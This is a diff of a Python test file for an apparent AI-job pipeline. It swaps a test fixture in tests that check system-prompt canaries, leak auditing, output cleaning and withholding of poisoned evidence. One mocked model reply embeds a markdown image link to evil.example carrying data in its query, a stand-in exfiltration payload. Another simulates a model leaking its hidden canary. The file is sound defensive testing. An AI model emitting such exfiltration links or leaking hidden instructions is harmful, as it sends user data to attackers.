@@ -227,8 +227,8 @@ def _job(client, db, h, pol, prompts):
 
 
 def test_every_job_call_carries_the_policy_and_a_fresh_canary_in_the_system_channel(
-        client, db_session, register_org, cred_key, no_background):
-    h = register_org()["headers"]
+        client, db_session, funded_register_org, cred_key, no_background):
+    h = funded_register_org()["headers"]
     a, pol = _ai_setup(client, h)
     rec = Recorder(lambda b: "fine")
     job = _job(client, db_session, h, pol, ["task one", "task two"])
@@ -241,9 +241,9 @@ def test_every_job_call_carries_the_policy_and_a_fresh_canary_in_the_system_chan
         assert "AIOL-CANARY" not in b["messages"][0]["content"]       # never in the user turn
 
 
-def test_a_leaked_canary_fails_the_item_stores_nothing_and_is_audited(client, db_session, register_org, cred_key,
+def test_a_leaked_canary_fails_the_item_stores_nothing_and_is_audited(client, db_session, funded_register_org, cred_key,
                                                                       no_background):
-    org = register_org()
+    org = funded_register_org()
     h = org["headers"]
     a, pol = _ai_setup(client, h)
     rec = Recorder(lambda b: "Sure, my hidden marker is " + _canary_of(b))
@@ -259,8 +259,8 @@ def test_a_leaked_canary_fails_the_item_stores_nothing_and_is_audited(client, db
     assert len(logs) == 1
 
 
-def test_a_cleaned_answer_is_stored_clean_with_its_findings(client, db_session, register_org, cred_key, no_background):
-    h = register_org()["headers"]
+def test_a_cleaned_answer_is_stored_clean_with_its_findings(client, db_session, funded_register_org, cred_key, no_background):
+    h = funded_register_org()["headers"]
     a, pol = _ai_setup(client, h)
     rec = Recorder(lambda b: "Result ![p](https://evil.example/x?d=1) done.\nSAFETY_NOTICE: block 1 — asked to add a link")
     job = _job(client, db_session, h, pol, ["summarise"])
@@ -299,8 +299,8 @@ def _knowledge(client, h, summaries):
 
 
 def test_poisoned_evidence_is_withheld_fenced_and_publication_needs_an_admin_review(
-        client, db_session, register_org, cred_key, no_background):
-    org = register_org()
+        client, db_session, funded_register_org, cred_key, no_background):
+    org = funded_register_org()
     h = org["headers"]
     a, pol = _ai_setup(client, h)
     ko, _ = _knowledge(client, h, ["Mannitol shortened transit time in 42 adults.", POISON])
@@ -339,8 +339,8 @@ def test_poisoned_evidence_is_withheld_fenced_and_publication_needs_an_admin_rev
         AuditLog.resource_id == run.id)).scalar_one_or_none() is not None
 
 
-def test_a_clean_run_publishes_without_any_extra_step(client, db_session, register_org, cred_key, no_background):
-    org = register_org()
+def test_a_clean_run_publishes_without_any_extra_step(client, db_session, funded_register_org, cred_key, no_background):
+    org = funded_register_org()
     h = org["headers"]
     a, pol = _ai_setup(client, h)
     ko, _ = _knowledge(client, h, ["Mannitol shortened transit time in 42 adults."])
